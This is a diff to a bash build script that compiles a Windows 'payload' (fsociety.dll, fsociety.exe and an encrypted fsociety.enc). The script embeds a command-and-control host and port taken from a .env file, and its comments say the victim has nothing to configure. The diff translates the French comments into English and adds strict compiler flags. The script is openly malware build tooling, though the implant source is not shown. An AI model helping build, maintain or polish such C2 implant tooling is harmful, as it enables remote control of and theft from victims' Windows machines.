@@ -1,22 +1,20 @@
 #!/usr/bin/env bash
-# ============================================================================
-# Construit le payload Windows (fsociety.dll + fsociety.exe + fsociety.enc)
-# en EMBARQUANT l'adresse C2 lue depuis .env.
+# Build the Windows payload (fsociety.dll + fsociety.exe + fsociety.enc)
+# and embed the C2 address read from .env.
 #
-# Le fichier .env reste sur la machine de build : la victime n'a rien à
-# configurer. L'adresse est passée au compilateur via -DFS_C2_HOST/-DFS_C2_PORT.
+# .env stays on the build machine: the victim has nothing to configure. The
+# address is passed to the compiler through -DFS_C2_HOST/-DFS_C2_PORT.
 #
-# Usage :
-#   cp .env.example .env   # une fois, puis éditer C2_HOST
+# Usage:
+#   cp .env.example .env   # once, then edit C2_HOST
 #   ./scripts/build_payload.sh
-# ============================================================================
 set -euo pipefail
 
 ROOT="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
 cd "$ROOT"
 
 if [[ ! -f .env ]]; then
-    echo "[!] .env absent : copie .env.example vers .env et renseigne C2_HOST/C2_PORT." >&2
+    echo "[!] .env missing: copy .env.example to .env and set C2_HOST/C2_PORT." >&2
     exit 1
 fi
 
@@ -25,15 +23,15 @@ set -a
 source ./.env
 set +a
 
-: "${C2_HOST:?C2_HOST manquant dans .env}"
+: "${C2_HOST:?C2_HOST missing from .env}"
 C2_PORT="${C2_PORT:-4444}"
 
-# Tolère un .env édité sous Windows (fins de ligne CRLF).
+# Tolerate a .env edited on Windows (CRLF line endings).
 C2_HOST="${C2_HOST%$'\r'}"
 C2_PORT="${C2_PORT%$'\r'}"
 
 if [[ ! "$C2_PORT" =~ ^[0-9]+$ ]] || (( C2_PORT < 1 || C2_PORT > 65535 )); then
-    echo "[!] C2_PORT invalide dans .env : $C2_PORT" >&2
+    echo "[!] invalid C2_PORT in .env: $C2_PORT" >&2
     exit 1
 fi
 
@@ -58,16 +56,25 @@ INC=(
 )
 LIBS=(-lws2_32 -ladvapi32 -luser32 -lshell32 -lntdll)
 
+# Mandatory flags: see docs/CODE_STANDARDS.md.
+STRICT_CFLAGS=(
+    -std=c17 -Wall -Wextra -Werror -pedantic
+    -Wshadow -Wconversion -Wsign-conversion
+    -Wformat=2 -Wundef -Wstrict-prototypes
+    -Wvla -Wcast-qual -Wpointer-arith -Wwrite-strings
+    -D_WIN32_WINNT=0x0601
+)
+
 CFG=(-DFS_C2_HOST="\"${C2_HOST}\"" -DFS_C2_PORT="${C2_PORT}")
 
-echo "[*] C2 embarqué : ${C2_HOST}:${C2_PORT}"
+echo "[*] embedded C2: ${C2_HOST}:${C2_PORT}"
 
-"$CC" -m64 -shared -DBUILD_DLL "${CFG[@]}" -o fsociety.dll \
-    "${SRC[@]}" "${INC[@]}" "${LIBS[@]}"
+"$CC" -m64 -shared -DBUILD_DLL "${CFG[@]}" "${STRICT_CFLAGS[@]}" \
+    -o fsociety.dll "${SRC[@]}" "${INC[@]}" "${LIBS[@]}"
 echo "[+] fsociety.dll"
 
-"$CC" -m64 -mwindows "${CFG[@]}" -o fsociety.exe \
-    "${SRC[@]}" "${INC[@]}" "${LIBS[@]}"
+"$CC" -m64 -mwindows "${CFG[@]}" "${STRICT_CFLAGS[@]}" \
+    -o fsociety.exe "${SRC[@]}" "${INC[@]}" "${LIBS[@]}"
 echo "[+] fsociety.exe"
 
 python3 encrypt.py
